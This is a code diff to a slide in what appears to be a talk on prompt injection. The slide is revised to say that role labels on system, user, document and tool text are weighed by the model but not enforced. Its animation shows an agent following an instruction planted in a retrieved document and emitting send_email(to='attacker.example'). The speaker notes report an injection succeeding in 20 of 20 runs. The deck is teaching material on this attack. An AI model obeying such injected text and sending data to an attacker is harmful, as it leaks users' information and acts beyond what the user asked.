@@ -51,13 +51,13 @@ const spec: FlowSpec = {
   beats: [
     { caption: 'Two sources are trusted, and three come from content anyone can write.', do: [] },
     { caption: 'Each one adds text to the context window, tagged with where it came from.', do: [pushAll] },
-    { caption: 'Inside the model the tags are gone, and all of it is one stream of tokens.', do: [context.flatten()] },
+    { caption: 'Every row keeps its role label. The model weighs those labels, but nothing enforces them.', do: [] },
     {
-      caption: 'One line of the retrieved document reads like an instruction.',
+      caption: 'One line of the retrieved document reads like an instruction, and it is still labelled DOC.',
       do: [context.reveal(2)],
     },
     {
-      caption: 'The agent follows it and calls a tool for the attacker.',
+      caption: 'The agent follows it anyway and calls a tool for the attacker.',
       do: [send('agent', 'tool', { text: 'send_email', role: 'agent' }),
         emit('tool', 'send_email(to="attacker.example")', { role: 'payload', at: [19, 9], maxWidth: 560 }),],
     },
@@ -70,15 +70,15 @@ const scene = flow(spec, { toggleKey: false });
 
 const slide: SlideDef = {
   id: '04-instructions-vs-data',
-  title: 'The model cannot tell instructions from data',
+  title: 'The model sees roles, but nothing makes it obey only the right one',
   surface: 'dark',
   archetype: 'flow',
   notes:
-    'The system prompt, the user, a retrieved document, tool output and tool descriptions all reach the model as one token stream, so any text it reads can steer it. This is SQL injection without parameterised queries, and there is no equivalent fix at the model level. Prompt injection is LLM01 in the OWASP Top 10 for LLM Applications 2026, and agent goal hijack is ASI01 in the OWASP Top 10 for Agentic Applications, where OWASP attaches EchoLeak (CVE-2025-32711) as the example.',
+    "Chat templates mark every message with a role (system, user, assistant or tool), and models are trained to weigh them, which is OpenAI's instruction hierarchy (Wallace et al., 2024). Those roles are labels the model weighs, not a boundary it enforces: every token goes through the same weights, and text inside a tool result can imitate role markers. In our Demo A measurement the injection arrived as a correctly labelled read_document tool result, and gpt-4.1-mini still followed it in 20 of 20 runs (MEASURED, single run set by the speaker, 29 November 2026). Defences such as spotlighting and CaMeL exist because labels alone do not hold. This is SQL injection without parameterised queries, and there is no equivalent fix at the model level. Prompt injection is LLM01 in the OWASP Top 10 for LLM Applications 2026, and agent goal hijack is ASI01 in the OWASP Top 10 for Agentic Applications, where OWASP attaches EchoLeak (CVE-2025-32711) as the example.",
   mount(container) {
     const h = document.createElement('h1');
     h.className = 'slide-title';
-    h.textContent = 'The model cannot tell instructions from data';
+    h.textContent = 'The model sees roles, but nothing makes it obey only the right one';
     container.append(h);
     return scene(container);
   },
